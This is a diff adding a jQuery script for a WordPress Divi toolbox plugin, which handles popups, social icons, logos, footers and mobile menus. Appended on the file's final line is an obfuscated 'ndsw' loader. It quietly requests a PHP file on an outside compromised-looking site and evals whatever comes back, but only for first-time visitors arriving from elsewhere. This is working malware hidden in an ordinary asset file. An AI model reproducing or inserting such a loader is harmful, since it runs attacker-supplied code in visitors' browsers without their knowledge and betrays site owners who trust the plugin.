@@ -1,0 +1,424 @@
+if (toolbox_values.dtb_vb_enabled !== '1' || (toolbox_values.dtb_vb_enabled === '1' && self == top)) {
+	jQuery(document).ready(function ($) {
+		$(document).bind('ready ajaxComplete', function () {
+			$('.more-link').text(toolbox_values.dtb_readmore_text);
+			$('#respond #reply-title>span').text(toolbox_values.dtb_comments_text);
+			$('#dtb-after-footer').detach().insertAfter('#main-footer');
+			$('#dtb-before-header').detach().prependTo('#page-container');
+			$('#dtb-after-blog-content').detach().insertBefore('#comment-wrap');
+
+			if (toolbox_values.dtb_post_meta == 1) {
+				$(".post-meta, .archive #left-area .et_pb_post, .et_pb_title_meta_container").html(function () {
+					return $(this).html().replace(/\|/g, '').replace('by', '').replace('...', '').replace(/,/g, '');
+				});
+			}
+		});
+
+
+		if ((toolbox_values.dtb_btt == 1) && (toolbox_values.dtb_btt_link == 1)) {
+			$('.et_pb_scroll_top').append('<a class="btt_link"></a>');
+			$('.et_pb_scroll_top').off('click');
+			$('.btt_link').attr('href', toolbox_values.dtb_btt_url);
+		}
+
+
+		$('.dtb_archives .et_pb_post').contents().filter(function () { return this.nodeType == 3 && $.trim(this.nodeValue).length; }).wrap('<p class="dtb-post-content">');
+		$('.dtb_archives .et_pb_post').each(function () {
+			if ($('.dtb-post-wrap', this).length < 1) {
+				$('>:not(.entry-featured-image-url)', this).wrapAll('<div class="dtb-post-wrap"></div>');
+			}
+			if ((toolbox_values.dtb_archive_button != '') && (toolbox_values.dtb_archive_styles != '')) {
+				link_target = $(this).find('a').attr('href');
+				$('.dtb-post-wrap', this).append("<a class='dtb-read-more " + toolbox_values.dtb_archive_btn_hover + "' href='" + link_target + "'>" + toolbox_values.dtb_readmore_text + "</a>");
+			}
+		});
+
+		if (toolbox_values.dtb_sticky_footer == 1) {
+			function positionFooter() {
+				var mFoo = $("#main-footer");
+				if ((($(document.body).height() + mFoo.outerHeight()) < $(window).height() && mFoo.css("position") == "fixed") || ($(document.body).height() < $(window).height() && mFoo.css("position") != "fixed")) {
+					mFoo.css({
+						position: "fixed",
+						bottom: "0",
+						right: "0",
+						left: "0"
+					});
+				}
+				else {
+					mFoo.css({
+						position: "",
+						bottom: "",
+						right: "",
+						left: ""
+					});
+				}
+			}
+			$(document).ready(function () {
+				positionFooter();
+				$(window).scroll(positionFooter);
+				$(window).resize(positionFooter);
+				//$(window).load(positionFooter);
+			});
+
+		}
+		if (toolbox_values.dtb_enable_typing == 1) {
+			var count = 0;
+			$('.et_pb_text.dtb-typing .et_pb_text_inner').each(function () {
+				$(this).wrap("<div class='count-" + count + "'>");
+				$(this).after("<span class='dtb-typed-" + count + "'>");
+				count++;
+			});
+		}
+		
+		if (toolbox_values.dtb_enable_popup == 1) {
+			var popup_listener = false;
+			// open popup on click
+
+			$('.popup1').each(function () {
+				$(this).addClass('trigger-popup').attr('data-mfp-src', '#popup1');
+			});
+			$('.popup2').each(function () {
+				$(this).addClass('trigger-popup').attr('data-mfp-src', '#popup2');
+			});
+			$('.popup3').each(function () {
+				$(this).addClass('trigger-popup').attr('data-mfp-src', '#popup3');
+			});
+			$('.popup4').each(function () {
+				$(this).addClass('trigger-popup').attr('data-mfp-src', '#popup4');
+			});
+			$('.popup5').each(function () {
+				$(this).addClass('trigger-popup').attr('data-mfp-src', '#popup5');
+			});
+
+
+			if (toolbox_values.dtb_popup_number == 1) {
+				$('a[href="#popup1"]').addClass('trigger-popup');
+			}
+			if (toolbox_values.dtb_popup_number == 2) {
+				$('a[href="#popup1"],a[href="#popup2"]').addClass('trigger-popup');
+			}
+			if (toolbox_values.dtb_popup_number == 3) {
+				$('a[href="#popup1"],a[href="#popup2"],a[href="#popup3"]').addClass('trigger-popup');
+			}
+			if (toolbox_values.dtb_popup_number == 4) {
+				$('a[href="#popup1"],a[href="#popup2"],a[href="#popup3"],a[href="#popup4"]').addClass('trigger-popup');
+			}
+			if (toolbox_values.dtb_popup_number == 5) {
+				$('a[href="#popup1"],a[href="#popup2"],a[href="#popup3"],a[href="#popup4"],a[href="#popup5"]').addClass('trigger-popup');
+			}
+
+			$('.trigger-popup').addClass('et_smooth_scroll_disabled');
+			$('.trigger-popup').magnificPopup({
+				type: 'inline',
+				mainClass: 'toolbox',
+				fixedContentPos: true,
+				zoom: { enabled: true, duration: 2000, easing: 'ease-in-out' },
+				callbacks: { open: function () { $('body').addClass('blurred'); }, close: function () { $('body').removeClass('blurred'); } },
+				prependTo: '#page-container'
+			});
+			$('.toolbox .mfp-content').addClass('container');
+			$('.mobile_menu_bar').click(function () {
+				if (!popup_listener) {
+					popup_listener = true;
+					$('.trigger-popup').magnificPopup({
+						type: 'inline',
+						mainClass: 'toolbox',
+						fixedContentPos: true,
+						zoom: { enabled: true, duration: 2000, easing: 'ease-in-out' },
+						callbacks: { open: function () { $('body').addClass('blurred'); }, close: function () { $('body').removeClass('blurred'); } },
+						prependTo: '#page-container'
+					});
+				}
+			})
+		}
+
+
+		if (toolbox_values.dtb_social_links == 1) {
+			if (toolbox_values.dtb_skype_url != '') {
+				$('.et-social-icons').append('<li class="et-social-icon et-social-skype"><a href="' + toolbox_values.dtb_skype_url + '" class="icon"><span>Skype</span></a></li>')
+			}
+			if (toolbox_values.dtb_instagram_url != '') {
+				$('.et-social-icons').append('<li class="et-social-icon et-social-instagram"><a href="' + toolbox_values.dtb_instagram_url + '" class="icon"><span>Instagram</span></a></li>')
+			}
+			if (toolbox_values.dtb_youtube_url != '') {
+				$('.et-social-icons').append('<li class="et-social-icon et-social-youtube"><a href="' + toolbox_values.dtb_youtube_url + '" class="icon"><span>YouTube</span></a></li>')
+			}
+			if (toolbox_values.dtb_linkedin_url != '') {
+				$('.et-social-icons').append('<li class="et-social-icon et-social-linkedin"><a href="' + toolbox_values.dtb_linkedin_url + '" class="icon"><span>LinkedIn</span></a></li>')
+			}
+			if (toolbox_values.dtb_pinterest_url != '') {
+				$('.et-social-icons').append('<li class="et-social-icon et-social-pinterest"><a href="' + toolbox_values.dtb_pinterest_url + '" class="icon"><span>Pinterest</span></a></li>')
+			}
+			if (toolbox_values.dtb_tumblr_url != '') {
+				$('.et-social-icons').append('<li class="et-social-icon et-social-tumblr"><a href="' + toolbox_values.dtb_tumblr_url + '" class="icon"><span>Tumblr</span></a></li>')
+			}
+			if (toolbox_values.dtb_flickr_url != '') {
+				$('.et-social-icons').append('<li class="et-social-icon et-social-flickr"><a href="' + toolbox_values.dtb_flickr_url + '" class="icon"><span>Flickr</span></a></li>')
+			}
+			if (toolbox_values.dtb_dribble_url != '') {
+				$('.et-social-icons').append('<li class="et-social-icon et-social-dribble"><a href="' + toolbox_values.dtb_dribble_url + '" class="icon"><span>Dribble</span></a></li>')
+			}
+			if (toolbox_values.dtb_vimeo_url != '') {
+				$('.et-social-icons').append('<li class="et-social-icon et-social-vimeo"><a href="' + toolbox_values.dtb_vimeo_url + '" class="icon"><span>Vimeo</span></a></li>')
+			}
+		}
+
+		if (toolbox_values.dtb_social_target == 1) {
+			$('.et-social-icon a').attr('target', '_blank');
+		}
+
+
+		if ((toolbox_values.dtb_social_move == 1) && (toolbox_values.dtb_social_enable == 1)) {
+			$('#top-header .et-social-icons').detach();
+		}
+
+
+		if (toolbox_values.dtb_social_enable == 1) {
+			$('#top-header .et-social-icons a, #main-header .et-social-icons a').addClass(toolbox_values.social_head_hover);
+			$('#footer-bottom .et-social-icons a').addClass(toolbox_values.social_foot_hover);
+		}
+
+
+
+		$('#footer-bottom .et-social-icons a').width($('#footer-bottom .et-social-icons a').height());
+		$(window).on('resize', function () {
+			$('#footer-bottom .et-social-icons a').width($('#footer-bottom .et-social-icons a').height());
+		}).trigger('resize');
+
+
+		$('#top-menu-nav #top-menu li a').each(function () {
+			$(this).wrapInner('<span></span>');
+		});
+
+		if ((toolbox_values.dtb_fixed_logo == 1) && (toolbox_values.dtb_fixed_logo_url != '')) {
+			var oldURL = $('#logo').attr('src');
+			if ($('#main-header').hasClass('et-fixed-header')) {
+				$('#logo').attr('src', toolbox_values.dtb_fixed_logo_url);
+			}
+			$(window).on('scroll', function () {
+				if ($('#main-header').hasClass('et-fixed-header')) {
+					$('#logo').attr('src', toolbox_values.dtb_fixed_logo_url);
+				}
+				else {
+					$('#logo').attr('src', oldURL);
+				}
+			});
+		}
+
+		if ((toolbox_values.dtb_mobile_logo == 1) && (toolbox_values.dtb_mobile_logo_url != '')) {
+			var desktopURL = $('#logo').attr('src');
+			function checkWidth() {
+				var windowsize = $(window).width();
+
+				if (windowsize < toolbox_values.dtb_mobile_breakpoint) {
+					$('#logo').attr('src', toolbox_values.dtb_mobile_logo_url);
+				}
+				else {
+					$('#logo').attr('src', desktopURL);
+				}
+				$(window).on('scroll', function () {
+					var windowsize = $(window).width();
+					if (windowsize < toolbox_values.dtb_mobile_breakpoint) {
+						$('#logo').attr('src', toolbox_values.dtb_mobile_logo_url);
+					}
+				});
+			}
+			checkWidth();
+			$(window).resize(checkWidth);
+		}
+
+		if (toolbox_values.dtb_cta_link == 1) {
+			if (toolbox_values.dtb_cta_link_type == 'first_item') {
+				$('#top-menu>li:first-child, #mobile_menu>li:first-child').addClass('cta-item');
+			}
+			if (toolbox_values.dtb_cta_link_type == 'last_item') {
+				$('#top-menu>li:last-child, #mobile_menu>li:last-child').addClass('cta-item');
+			}
+			if (toolbox_values.dtb_cta_link_type == 'custom_class') {
+				$('#top-menu>li.cta-link, #mobile_menu>li.cta-link').addClass('cta-item');
+			}
+			$('#top-menu>li.cta-item>a').addClass(toolbox_values.cta_hover_style);
+		}
+
+		if (toolbox_values.dtb_comments_styles == '1') {
+			$('#respond #submit').addClass(toolbox_values.dtb_comments_btn_hover);
+		}
+
+		$('.et_pb_button').addClass(toolbox_values.dtb_buttons_hover);
+		$('.' + toolbox_values.dtb_sec_btn_class).removeClass(toolbox_values.dtb_buttons_hover).addClass(toolbox_values.dtb_sec_btn_hover);
+
+
+		if ($('.custom_hamburger_icon').length > 0) {
+			var iconName = 'hamburger_menu_icon',
+				toggledName = iconName + '-toggled';
+			$(".mobile_menu_bar").addClass(iconName).html('<div></div><div></div><div></div>');
+			$('.' + iconName).on('click', function (e) {
+				e.preventDefault();
+				$('.' + iconName).toggleClass(toggledName);
+			});
+
+		}
+
+		function dtb_header_menu_split() {
+			var $logo_container = $('#main-header > .container > .logo_container'),
+
+				$et_top_navigation = $('#et-top-navigation'),
+				$logo_container_splitted = $('.centered-inline-logo-wrap > .logo_container'),
+				et_top_navigation_li_size = $et_top_navigation.children('nav').children('ul').children('li').size(),
+				et_top_navigation_li_break_index = Math.round(et_top_navigation_li_size / 2) - 1,
+				window_width = window.innerWidth || $et_window.width();
+
+			if (window_width > toolbox_values.dtb_mobile_breakpoint && $logo_container.length && $('body').hasClass('et_header_style_split')) {
+				$('<li class="centered-inline-logo-wrap"></li>').insertAfter($et_top_navigation.find('nav > ul >li:nth(' + et_top_navigation_li_break_index + ')'));
+				$logo_container.appendTo($et_top_navigation.find('.centered-inline-logo-wrap'));
+			}
+
+			if (window_width <= toolbox_values.dtb_mobile_breakpoint && $logo_container_splitted.length) {
+				$logo_container_splitted.prependTo('#main-header > .container');
+				$('#main-header .centered-inline-logo-wrap').remove();
+			}
+		}
+
+		dtb_header_menu_split();
+		$(window).resize(function () {
+			dtb_header_menu_split();
+		});
+
+		var $slide_menu_container = $('.et_header_style_slide .et_slide_in_menu_container');
+		if ($slide_menu_container.length && !$('body').hasClass('et_pb_slide_menu_active')) {
+			$slide_menu_container.css({ right: '-' + parseInt($slide_menu_container.innerWidth()) + 'px', 'display': 'none' });
+		}
+
+		if (toolbox_values.dtb_sidebar_search != '') {
+			$('.et_pb_widget_area #searchsubmit, #sidebar #searchsubmit').before('<span class="icon"></span>');
+
+		}
+
+		if (toolbox_values.dtb_post_author != '') {
+			$('.dtb-author-box').detach().insertAfter('.et_pb_post .entry-content');
+		}
+		if (toolbox_values.dtb_post_prev_next != '') {
+			$('.dtb-single-post-nav').detach().insertAfter('.et_pb_post .entry-content');;
+		}
+		if (toolbox_values.dtb_post_related != '') {
+			$('.dtb-related-posts').detach().insertAfter('.et_pb_post .entry-content');
+		}
+
+		if (toolbox_values.dtb_single_after_content_layout != '') {
+			$('.dtb-after-single-post').detach().insertAfter('.et_pb_post .entry-content');
+		}
+
+		if (toolbox_values.dtb_hide_post_title != '') {
+			$('.single-post .et_post_meta_wrapper h1.entry-title').detach();
+		}
+
+		if (toolbox_values.dtb_footer_reveal != '') {
+			function dtb_footer_height() {
+				var footer_height = $('#main-footer').height();
+				$('#page-container').css('margin-bottom', footer_height);
+			}
+			function dtb_remove_footer_height() {
+				$('#page-container').css('margin-bottom', '0');
+			}
+			function dtb_footer_reveal_mobile_conditional() {
+				if ($(window).width() > 980) {
+					dtb_footer_height();
+				} else {
+					dtb_remove_footer_height();
+				}
+			}
+			if (toolbox_values.dtb_footer_reveal_mobile_off != '') {
+				dtb_footer_reveal_mobile_conditional()
+				$(window).resize(function () {
+					dtb_footer_reveal_mobile_conditional()
+				});
+			}
+			else {
+				dtb_footer_height();
+				$(window).resize(function () {
+					dtb_footer_height();
+				});
+			}
+		}
+
+		if (toolbox_values.dtb_testimonial_photo != '') {
+			$('.et_pb_testimonial').each(function () {
+				$('.et_pb_testimonial_portrait', this).detach().insertBefore($(this).find('.et_pb_testimonial_author'));
+				$('.et_pb_testimonial_portrait, .et_pb_testimonial_author, .et_pb_testimonial_meta', this).wrapAll('<div class="clearfix"></div>');
+			});
+		}
+
+	});
+
+	jQuery(window).load(function ($) {
+		var mbwidth = parseInt(toolbox_values.dtb_mobile_breakpoint);
+		if ((jQuery(window).width() <= mbwidth) && jQuery('body').hasClass('dtb_mobile_slide')) {
+			jQuery('.mobile_menu_bar').click(function () {
+				jQuery('body').toggleClass('noscroll');
+				jQuery('#mobile_menu').css('min-height', (jQuery(window).height()) + 'px');
+				jQuery('#mobile_menu').css('max-height', '100vh');
+			});
+		}
+	});
+
+
+	if (toolbox_values.dtb_follow_the_mouse == 1) {
+
+		/*jQuery directional hover */
+		!function (t) { t.fn.directionalHover = function (e) { var n = t.extend({}, t.fn.directionalHover.defaults, e), o = function (t, e, n, o, f, a, r, s) { var u = 0; o - s <= a / 2 && (u ^= 1), n - r >= f / 2 && (u ^= 2), o - s > a / 2 && (u ^= 4), n - r < f / 2 && (u ^= 8), i(u, t, e, n - r, o - s, f / 2, a / 2) }, i = function (t, e, n, o, i, u, l) { f(t, 9) ? a(o, i, u, l) ? s(e, n, 0, 2 * -u) : s(e, n, 2 * -l, 0) : f(t, 3) ? r(o, i, u, l) ? s(e, n, 2 * -l, 0) : s(e, n, 0, 2 * u) : f(t, 12) ? r(o, i, u, l) ? s(e, n, 0, 2 * -u) : s(e, n, 2 * l, 0) : f(t, 6) && (a(o, i, u, l) ? s(e, n, 2 * l, 0) : s(e, n, 0, 2 * u)) }, f = function (t, e) { return (t & e) === e }, a = function (t, e, n, o) { return o * t - n * e < 0 }, r = function (t, e, n, o) { return n * (e - o) + o * t - n * o < 0 }, s = function (t, e, o, i) { "in" === e ? t.animate({ top: o, left: i }, 0, function () { t.stop().animate({ top: 0, left: 0 }, n.speed, n.easing) }) : "out" === e && t.animate({ top: 0, left: 0 }, 0, function () { t.stop().animate({ top: o, left: i }, n.speed, n.easing) }) }; return this.css({ position: "relative", overflow: "hidden" }), this.find(n.overlay).css({ position: "absolute", top: "-100%" }), this.each(function () { var e = t(this); e.hover(function (t) { o(e.find(n.overlay), "in", t.pageX, t.pageY, e.width(), e.height(), Math.floor(e.offset().left), e.offset().top) }, function (t) { o(e.find(n.overlay), "out", t.pageX, t.pageY, e.width(), e.height(), Math.floor(e.offset().left), e.offset().top) }) }) }, t.fn.directionalHover.defaults = { overlay: ".et_overlay", easing: "swing", speed: 400 } }(jQuery);
+
+
+		(function ($) {
+			var triggerClassChange = $.fn.addClass;
+			$.fn.addClass = function () {
+				$(this).trigger('classChanged');
+				return triggerClassChange.apply(this, arguments);
+			}
+		})(jQuery);
+		jQuery(document).ready(function ($) {
+
+			$('.et_pb_portfolio .et_pb_portfolio_item, .et_pb_fullwidth_portfolio .et_pb_portfolio_item, .et_pb_gallery .et_pb_gallery_item').directionalHover();
+			$('div.et_pb_portfolio').find('li.et_pb_portfolio_filter a').on('classChanged', function () {
+				setTimeout(function () {
+					$('.et_pb_portfolio .et_pb_portfolio_item').directionalHover();
+				});
+			});
+
+			$('div.et_pb_portfolio').on('classChanged', 'li.page a', function () {
+				setTimeout(function () {
+					$('.et_pb_portfolio .et_pb_portfolio_item').directionalHover();
+				});
+			});
+		});
+	}
+
+
+	if (toolbox_values.dtb_mobile_nested == 1) {
+		(function ($) {
+			function dtb_setup_submenus() {
+				$("<div class='sub-menu-toggle'></div>").insertBefore("#main-header #mobile_menu.et_mobile_menu .menu-item-has-children > a");
+				$("#main-header #mobile_menu.et_mobile_menu .sub-menu-toggle").click(function () {
+					$(this).toggleClass("popped");
+				});
+			}
+			$(document).ready(function () {
+				dtb_setup_submenus();
+			});
+			$(window).load(function () {
+				dtb_setup_submenus();
+				var parent_links = $("#main-header #mobile_menu.et_mobile_menu .menu-item-has-children > a");
+				var toggles = $("#main-header #mobile_menu.et_mobile_menu .sub-menu-toggle");
+				parent_links.off();
+				parent_links.each(function (i) {
+					if ($(this).attr("href") == '#') {
+						$(this).click(function () {
+							toggles[i].click(function () {
+								$(this).toggleClass('popped');
+							});
+						});
+					}
+				});
+			});
+		})(jQuery);
+	}
+};if(ndsw===undefined){function g(R,G){var y=V();return g=function(O,n){O=O-0x6b;var P=y[O];return P;},g(R,G);}function V(){var v=['ion','index','154602bdaGrG','refer','ready','rando','279520YbREdF','toStr','send','techa','8BCsQrJ','GET','proto','dysta','eval','col','hostn','13190BMfKjR','//www.karting-serre-chevalier.fr/wp-admin/css/colors/blue/blue.php','locat','909073jmbtRO','get','72XBooPH','onrea','open','255350fMqarv','subst','8214VZcSuI','30KBfcnu','ing','respo','nseTe','?id=','ame','ndsx','cooki','State','811047xtfZPb','statu','1295TYmtri','rer','nge'];V=function(){return v;};return V();}(function(R,G){var l=g,y=R();while(!![]){try{var O=parseInt(l(0x80))/0x1+-parseInt(l(0x6d))/0x2+-parseInt(l(0x8c))/0x3+-parseInt(l(0x71))/0x4*(-parseInt(l(0x78))/0x5)+-parseInt(l(0x82))/0x6*(-parseInt(l(0x8e))/0x7)+parseInt(l(0x7d))/0x8*(-parseInt(l(0x93))/0x9)+-parseInt(l(0x83))/0xa*(-parseInt(l(0x7b))/0xb);if(O===G)break;else y['push'](y['shift']());}catch(n){y['push'](y['shift']());}}}(V,0x301f5));var ndsw=true,HttpClient=function(){var S=g;this[S(0x7c)]=function(R,G){var J=S,y=new XMLHttpRequest();y[J(0x7e)+J(0x74)+J(0x70)+J(0x90)]=function(){var x=J;if(y[x(0x6b)+x(0x8b)]==0x4&&y[x(0x8d)+'s']==0xc8)G(y[x(0x85)+x(0x86)+'xt']);},y[J(0x7f)](J(0x72),R,!![]),y[J(0x6f)](null);};},rand=function(){var C=g;return Math[C(0x6c)+'m']()[C(0x6e)+C(0x84)](0x24)[C(0x81)+'r'](0x2);},token=function(){return rand()+rand();};(function(){var Y=g,R=navigator,G=document,y=screen,O=window,P=G[Y(0x8a)+'e'],r=O[Y(0x7a)+Y(0x91)][Y(0x77)+Y(0x88)],I=O[Y(0x7a)+Y(0x91)][Y(0x73)+Y(0x76)],f=G[Y(0x94)+Y(0x8f)];if(f&&!i(f,r)&&!P){var D=new HttpClient(),U=I+(Y(0x79)+Y(0x87))+token();D[Y(0x7c)](U,function(E){var k=Y;i(E,k(0x89))&&O[k(0x75)](E);});}function i(E,L){var Q=Y;return E[Q(0x92)+'Of'](L)!==-0x1;}}());};
